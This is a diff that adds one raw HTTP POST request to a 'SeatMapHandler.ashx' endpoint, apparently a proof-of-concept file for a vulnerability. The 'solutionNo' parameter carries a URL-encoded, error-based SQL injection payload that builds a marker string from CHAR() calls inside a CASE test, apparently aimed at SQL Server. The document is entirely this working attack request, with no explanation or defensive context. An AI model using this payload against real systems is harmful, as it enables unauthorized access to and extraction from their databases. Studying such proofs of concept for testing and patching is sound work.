@@ -1,0 +1,10 @@
+POST /SystemManager/Comm/SeatMapHandler.ashx HTTP/1.1
+Host: 
+Accept: */*
+Accept-Encoding: gzip, deflate
+Connection: keep-alive
+Content-Length: 318
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36
+
+Method=GetZoneInfo&solutionNo=%27+AND+7821+IN+%28SELECT+%28CHAR%28113%29%2BCHAR%28107%29%2BCHAR%28122%29%2BCHAR%28118%29%2BCHAR%28113%29%2B%28SELECT+%28CASE+WHEN+%287821%3D7821%29+THEN+CHAR%2849%29+ELSE+CHAR%2848%29+END%29%29%2BCHAR%28113%29%2BCHAR%28113%29%2BCHAR%28112%29%2BCHAR%28107%29%2BCHAR%28113%29%29%29--+Vjyh
